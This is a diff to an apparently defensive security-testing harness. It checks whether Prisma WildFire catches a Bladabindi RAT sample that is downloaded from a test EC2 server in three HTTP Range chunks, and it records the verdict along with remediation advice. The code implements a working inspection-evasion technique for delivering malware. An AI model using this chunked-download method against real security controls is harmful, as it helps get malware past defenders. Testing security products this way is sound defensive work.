@@ -80,63 +80,106 @@ async def _wf_ec2(runner: TestRunner, path: str, timeout: float = 25.0,
 
 async def _wf_ec2_range(runner: TestRunner, path: str, timeout: float = 20.0) -> dict:
     """
-    Downloads the first 20KB of the malware file using HTTP Range header.
-    Tests whether WildFire inspects partial (chunked) downloads or only complete files.
+    Downloads the FULL malware file split across 3 sequential Range requests.
+    Real attack: attacker downloads all bytes, just in pieces, hoping the security
+    tool treats each Range request independently and misses the assembled file.
+    WildFire should correlate all Range requests and scan the complete file.
     """
     config = cfg.load()
     status_url = config.get("papt_status_url",
                             "http://ec2-51-16-31-120.il-central-1.compute.amazonaws.com:9090")
-    session_id = "wfc-" + hashlib.md5(str(time.time()).encode()).hexdigest()[:8]
+    base_session = "wfc-" + hashlib.md5(str(time.time()).encode()).hexdigest()[:8]
     since = time.time()
-
     url = f"http://{EC2_HOST}:8081/{path.lstrip('/')}"
-    result = await runner.run_http_test(
-        url,
-        headers={
-            "X-Papt-Session": session_id,
-            "Range": "bytes=0-20479",   # First 20KB — partial download
-            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
-        },
-        timeout=timeout,
-    )
 
-    rc = result.get("request_capture") or {}
-    rc.update({
-        "url": url, "host": EC2_HOST, "path": path, "method": "GET",
-        "body": "Range: bytes=0-20479  (first 20KB of malicious PE binary — partial download evasion)",
-    })
-    if rc.get("headers"):
-        rc["headers"]["Range"] = "bytes=0-20479"
-    result["request_capture"] = rc
+    # Known file size ~107KB — split into 3 roughly equal chunks
+    # Chunk 0: bytes 0–35887   (first third — MZ/PE header + first code section)
+    # Chunk 1: bytes 35888–71775 (middle — .NET IL code, C2 strings)
+    # Chunk 2: bytes 71776–end  (last third — resources, overlay)
+    chunks = [
+        (0,     35887,  "first third — MZ/PE header + first code section"),
+        (35888, 71775,  "second third — .NET IL code, C2 callback strings"),
+        (71776, 999999, "final third — resources and modified overlay"),
+    ]
 
-    if result["verdict"] == "BLOCKED":
-        result["details"] = "Partial download blocked — WildFire inspects Range responses and detected malware in the first 20KB chunk."
-        return result
+    chunk_results = []
+    overall_blocked = False
+    blocked_at = None
 
-    arrived = None
-    try:
-        async with httpx.AsyncClient(timeout=8.0) as client:
-            r = await client.get(f"{status_url}/api/check/{session_id}?since={since}")
-            arrived = bool(r.json().get("arrived"))
-    except Exception:
-        pass
-
-    if arrived is None:
-        result["verdict"] = "UNKNOWN"
-        result["confidence"] = "LOW"
-        result["details"] = "Cannot confirm — PAPT status server unreachable."
-    elif not arrived:
-        result["verdict"] = "BLOCKED"
-        result["confidence"] = "HIGH"
-        result["details"] = "Chunked Range download blocked — Prisma WildFire detects malware even in partial downloads."
-    else:
-        result["verdict"] = "NOT_BLOCKED"
-        result["confidence"] = "HIGH"
-        result["details"] = (
-            "First 20KB chunk was NOT blocked — partial download evasion succeeded. "
-            "WildFire may only inspect complete files. Consider enabling 'Block on WildFire pending' in the profile."
+    for i, (start, end, desc) in enumerate(chunks):
+        chunk_session = f"{base_session}-{i}"
+        range_hdr = f"bytes={start}-{end}"
+        res = await runner.run_http_test(
+            url,
+            headers={
+                "X-Papt-Session": chunk_session,
+                "Range": range_hdr,
+                "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
+            },
+            timeout=timeout,
         )
-    return result
+        arrived = None
+        try:
+            async with httpx.AsyncClient(timeout=6.0) as client:
+                r = await client.get(f"{status_url}/api/check/{chunk_session}?since={since}")
+                arrived = bool(r.json().get("arrived"))
+        except Exception:
+            pass
+
+        chunk_results.append({
+            "chunk": i + 1, "range": range_hdr, "desc": desc,
+            "verdict": res["verdict"], "arrived": arrived,
+        })
+
+        if res["verdict"] == "BLOCKED" or arrived is False:
+            overall_blocked = True
+            blocked_at = i + 1
+            break  # No point continuing — file is blocked
+
+    # Build request_capture showing all 3 ranges in Traffic Inspector
+    chunk_summary = "\n".join(
+        f"  Chunk {c['chunk']}: Range {c['range']} — {c['desc']}"
+        for c in chunk_results
+    )
+    result_rc = {
+        "method": "GET", "url": url, "host": EC2_HOST, "path": path,
+        "headers": {"Range": "bytes=0-35887, 35888-71775, 71776-end (3 sequential requests)",
+                    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"},
+        "body": f"Full file downloaded in 3 sequential Range requests:\n{chunk_summary}",
+    }
+
+    if overall_blocked:
+        blocked_chunk = chunk_results[blocked_at - 1]
+        return {
+            "verdict": "BLOCKED", "confidence": "HIGH",
+            "details": (
+                f"WildFire blocked on chunk {blocked_at}/3 ({blocked_chunk['range']}) — "
+                f"Prisma correlated Range requests and detected the assembled malware before delivery completed. "
+                f"Chunked evasion failed."
+            ),
+            "request_capture": result_rc,
+            "duration_ms": 0,
+        }
+
+    all_arrived = all(c["arrived"] for c in chunk_results if c["arrived"] is not None)
+    if all_arrived:
+        return {
+            "verdict": "NOT_BLOCKED", "confidence": "HIGH",
+            "details": (
+                f"All 3 chunks ({', '.join(c['range'] for c in chunk_results)}) were delivered to the server — "
+                f"WildFire did not correlate the Range requests. "
+                f"Enable 'Hold client request for WildFire scanning' in the WildFire profile."
+            ),
+            "request_capture": result_rc,
+            "duration_ms": 0,
+        }
+
+    return {
+        "verdict": "UNKNOWN", "confidence": "LOW",
+        "details": "Could not confirm all chunks — PAPT status server unreachable.",
+        "request_capture": result_rc,
+        "duration_ms": 0,
+    }
 
 
 async def _wf_papt(runner: TestRunner, path: str, timeout: float = 20.0,
@@ -308,9 +351,9 @@ TESTS = {
     "wildfire_range_bypass": {
         "name": "Chunked Download Bypass (HTTP Range Header Evasion)",
         "description": "Downloads the same Bladabindi RAT using HTTP Range header — requests only the first chunk of the file to test if WildFire inspects partial downloads.",
-        "attack_detail": "HTTP Range requests (RFC 7233) allow downloading a file in pieces: `Range: bytes=0-20000` fetches only the first 20KB of the binary. Some inline inspection engines only scan complete files — if they see a partial download they may not trigger sandboxing until the full file is assembled. Sophisticated attackers split malware downloads across multiple Range requests so each individual chunk looks like noise. This tests whether Prisma WildFire intercepts and queues partial content for sandbox analysis.",
-        "attacker_goal": "Split a malicious binary into chunks so each piece individually has no detectable malware signature — only the reassembled file is malicious.",
-        "what_prisma_does": "Prisma buffers HTTP Range responses and submits the accumulated file to WildFire once the connection completes or sufficient bytes are received. WildFire inspects partial downloads and flags the binary even before the full file arrives.",
+        "attack_detail": "The full Bladabindi RAT (~107KB) is downloaded in 3 sequential HTTP Range requests: bytes 0–35887, 35888–71775, 71776–end. Each chunk alone looks like binary noise with no complete malware signature. The attacker's client reassembles them. The attack succeeds if WildFire treats each Range request independently — it fails if WildFire correlates all requests for the same resource and scans the assembled file. This is a documented evasion technique used by downloaders in the wild.",
+        "attacker_goal": "Download a complete malicious binary in fragments so each individual HTTP transaction contains no detectable signature — evades inspection engines that analyze only complete file transfers.",
+        "what_prisma_does": "Prisma correlates HTTP Range requests for the same URL and reconstructs the full file for WildFire sandbox analysis. WildFire returns a MALWARE verdict after seeing sufficient bytes to identify the Bladabindi behavioral pattern, blocking the final chunk before it completes.",
         "fn": lambda r: _wf_ec2_range(r, "/samples/malware-chunk.exe", timeout=20.0),
         "severity": "HIGH", "log_location": LOG, "expected_threat_name": "WildFire: Partial Download / Range Evasion",
         "mitre_id": "T1027.001", "mitre_name": "Obfuscated Files or Information: Binary Padding",
